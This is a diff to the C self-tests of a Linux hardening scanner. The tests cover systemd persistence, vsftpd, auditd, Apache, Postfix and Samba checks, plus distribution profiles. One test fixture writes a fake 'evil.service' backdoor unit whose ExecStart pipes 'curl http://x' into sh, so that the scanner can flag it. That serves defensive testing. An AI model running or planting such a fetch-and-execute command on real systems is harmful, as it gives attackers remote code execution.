@@ -46,6 +46,7 @@ static void wfile(const char *path, const char *content)
     if (!f) { fprintf(stderr, "selftest_fix20261212n_b: cannot write %s\n", path); exit(1); }
     fputs(content, f);
     fclose(f);
+    chmod(path, 0644); /* deep17 umask 无关 */
 }
 static void vwfile(const char *abs, const char *content)
 {
@@ -190,7 +191,8 @@ static void test_persistence_setuid(void)
     const struct check_item *it = find_item("persistence_systemd");
     CHECK(scan_has_status(it, F_FAIL, "evil.service"));
     CHECK(!scan_has(it, "backup.service"));
-    CHECK(!scan_has(it, "vsftpd.service"));
+    /* deep14 B：vsftpd 未声明 required 时 /tmp Exec 单元按后门判定 */
+    CHECK(scan_has_status(it, F_FAIL, "vsftpd.service"));
     int n = -1;
     CHECK(fix_dry(it, &n) == 2 && n == 0); /* 无 destructive 门 */
     set_cfg("[core]\ndestructive = true\nquarantine_enabled = true\n");
@@ -283,6 +285,7 @@ static void test_vsftpd_permissions(void)
     reset_env();
     vwfile("/etc/os-release", "ID=linuxmint\nVERSION_ID=\"21.2\"\n");
     vwfile("/etc/linuxmint/info", "RELEASE=21.2\n");
+    set_cfg("[scenario]\nrequired_services = vsftpd\n");
     vwfile("/etc/vsftpd.conf",
            "anonymous_enable = YES\nlocal_enable=NO\nanon_root=/var/ftp/\n");
     const struct check_item *vs = find_item("mint_vsftpd_anon");
@@ -313,7 +316,7 @@ static void test_auditd_banners_desktop(void)
     const struct check_item *au = find_item("auditd_config");
     CHECK(scan_status(au) == F_FAIL);
     vwfile("/etc/audit/auditd.conf",
-           "space_left_action = syslog\naction_mail_acct = root\nadmin_space_left_action = syslog\nmax_log_file_action = keep_logs\n");
+           "space_left_action = syslog\naction_mail_acct = root\nadmin_space_left_action = syslog\nmax_log_file_action = keep_logs\nmax_log_file = 32\nnum_logs = 5\nspace_left = 75\nadmin_space_left = 50\n");
     CHECK(scan_status(au) != F_FAIL);
 
     reset_env();
@@ -322,7 +325,7 @@ static void test_auditd_banners_desktop(void)
     vwfile("/etc/motd", "Welcome to the lab.\n");
     const struct check_item *bn = find_item("login_banners");
     int n = -1;
-    CHECK(fix_dry(bn, &n) == 2 && n == 0); /* 不整文件覆写 motd */
+    CHECK(fix_dry(bn, &n) == 0 && n == 1); /* deep14 C：追加授权文案，不整文件覆写 motd */
 
     reset_env();
     vwfile("/etc/lightdm/lightdm.conf",
@@ -343,18 +346,97 @@ static void test_profiles_config(void)
         if (!c) continue;
         CHECK(strstr(c, "checks.media_files.expected_values.cp_media = true") != NULL);
         CHECK(strstr(c, "checks.kernel_modules.expected_values.cp_kernel = true") != NULL);
-        CHECK(strstr(c, "checks.security_tools.fix_tier_override = cp-aggressive") != NULL);
-        CHECK(strstr(c, "checks.fail2ban.fix_tier_override = cp-aggressive") != NULL);
+        /* deep14 B：安全栈回 cp-core，不再降档 */
+        CHECK(strstr(c, "checks.security_tools.fix_tier_override = cp-aggressive") == NULL);
+        CHECK(strstr(c, "checks.fail2ban.fix_tier_override = cp-aggressive") == NULL);
+        CHECK(strstr(c, "checks.auditd_config.fix_tier_override = cp-aggressive") == NULL);
+        CHECK(strstr(c, "checks.aide_integrity.fix_tier_override = cp-core") != NULL);
+        CHECK(strstr(c, "cp_destructive = true") != NULL);
         CHECK(strstr(c, "checks.time_synchronization.fix_tier_override = cp-aggressive") != NULL);
         free(c);
     }
     char *c = NULL;
+    /* deep14 B 画像不串台 + deep23：DM 不预声明为必需服务；
+     * cp-mint=apache2，cp-debian=ssh/postfix，scenario 覆盖本层 */
     CHECK(eng_read("configs/profiles/cp-mint.conf", &c, NULL) == 0 && c &&
-          strstr(c, "required_services = vsftpd,ssh") != NULL);
+          strstr(c, "required_services = apache2\n") != NULL &&
+          strstr(c, "required_services = apache2 lightdm") == NULL &&
+          strstr(c, "required_services = vsftpd") == NULL &&
+          strstr(c, "apache_harden = true") != NULL &&
+          strstr(c, "allowed_packages = wireshark") != NULL);
     free(c); c = NULL;
     CHECK(eng_read("configs/profiles/cp-debian.conf", &c, NULL) == 0 && c &&
+          strstr(c, "required_services = ssh postfix\n") != NULL &&
+          strstr(c, "required_services = ssh postfix gdm3") == NULL &&
+          strstr(c, "required_services = apache2") == NULL &&
+          strstr(c, "postfix_harden = true") != NULL &&
           strstr(c, "required_software = chromium") != NULL);
     free(c);
+}
+
+static void test_deep14_b(void)
+{
+    int n = -1;
+    /* P0-1 cp 门：destructive=false + cp_destructive EV 放行 systemd 后门 */
+    reset_env();
+    cfg_ev("checks.persistence_systemd.expected_values.cp_destructive = true");
+    vwfile("/etc/systemd/system/evil.service",
+           "[Service]\nExecStart=/bin/sh -c \"curl http://x|sh\"\n");
+    const struct check_item *ps = find_item("persistence_systemd");
+    CHECK(fix_dry(ps, &n) == 0 && n >= 3);
+    /* P0-4 身份 oracle：ID=debian + 残留 linuxmint/info 不串台 */
+    reset_env();
+    vwfile("/etc/os-release", "ID=debian\nVERSION_ID=\"12\"\n");
+    vwfile("/etc/linuxmint/info", "RELEASE=21.2\n");
+    CHECK(ccs_distro_kind() == 2);
+    vwfile("/etc/os-release", "ID=linuxmint\nVERSION_ID=\"21.2\"\n");
+    CHECK(ccs_distro_kind() == 1);
+    /* Apache 加固 EV：ServerTokens/Indexes FAIL + fix 排队 */
+    reset_env();
+    cfg_ev("checks.svc_config.expected_values.apache_harden = true\n"
+           "checks.svc_config.expected_values.scope = warn-only");
+    vwfile("/etc/apache2/conf-available/security.conf",
+           "ServerTokens OS\nServerSignature On\nTraceEnable On\n");
+    vwfile("/etc/apache2/apache2.conf",
+           "<Directory /var/www/>\nOptions Indexes FollowSymLinks\n</Directory>\n");
+    const struct check_item *svc = find_item("svc_config");
+    CHECK(scan_has_status(svc, F_FAIL, "ServerTokens"));
+    CHECK(scan_has_status(svc, F_FAIL, "Indexes"));
+    CHECK(fix_dry(svc, &n) == 0 && n >= 3);
+    /* Postfix mynetworks：harden EV FAIL+fix；cp 无 EV 不碰 */
+    reset_env();
+    cfg_ev("checks.mta_local_only.expected_values.postfix_harden = true");
+    vwfile("/etc/postfix/main.cf",
+           "inet_interfaces = loopback-only\nmynetworks = 192.168.1.0/24\n");
+    const struct check_item *mta = find_item("mta_local_only");
+    CHECK(scan_has_status(mta, F_FAIL, "mynetworks"));
+    CHECK(fix_dry(mta, &n) == 0 && n >= 1);
+    reset_env();
+    cfg_ev("checks.persistence_systemd.expected_values.cp_destructive = true");
+    vwfile("/etc/postfix/main.cf",
+           "inet_interfaces = loopback-only\nmynetworks = 192.168.1.0/24\n");
+    CHECK(fix_dry(mta, &n) == 2 && n == 0);
+    /* Samba guest 映射 */
+    reset_env();
+    vwfile("/etc/samba/smb.conf",
+           "[global]\nmap to guest = bad user\n[share]\npath = /srv/share\nguest ok = no\n");
+    const struct check_item *smb = find_item("samba_shares");
+    CHECK(scan_has_status(smb, F_FAIL, "map to guest"));
+    CHECK(scan_has_status(smb, F_FAIL, "restrict anonymous"));
+    CHECK(fix_dry(smb, &n) == 0 && n >= 1);
+    /* vsftpd 未声明：匿名三键只 WARN 不 FAIL，fix 不拉起（无 danger 时跳过） */
+    reset_env();
+    vwfile("/etc/os-release", "ID=linuxmint\n");
+    vwfile("/etc/linuxmint/info", "RELEASE=21.2\n");
+    vwfile("/etc/vsftpd.conf", "anonymous_enable=NO\nlocal_enable=YES\n");
+    const struct check_item *vs = find_item("mint_vsftpd_anon");
+    CHECK(!scan_has_status(vs, F_FAIL, "anonymous_enable"));
+    CHECK(fix_dry(vs, &n) == 2);
+    /* FIX_ORDER：mint_vsftpd_anon 在 firewall/updates 之前 */
+    CHECK(registry_fix_order_index("mint_vsftpd_anon") <
+          registry_fix_order_index("firewall"));
+    CHECK(registry_fix_order_index("mta_local_only") <
+          registry_fix_order_index("updates"));
 }
 
 void run_fix20261212n_b_selftests(void)
@@ -378,6 +460,7 @@ void run_fix20261212n_b_selftests(void)
     test_vsftpd_permissions();
     test_auditd_banners_desktop();
     test_profiles_config();
+    test_deep14_b();
     cfg_reset();
     unsetenv("CCS_AUDIT_ROOT");
     free(root_env);
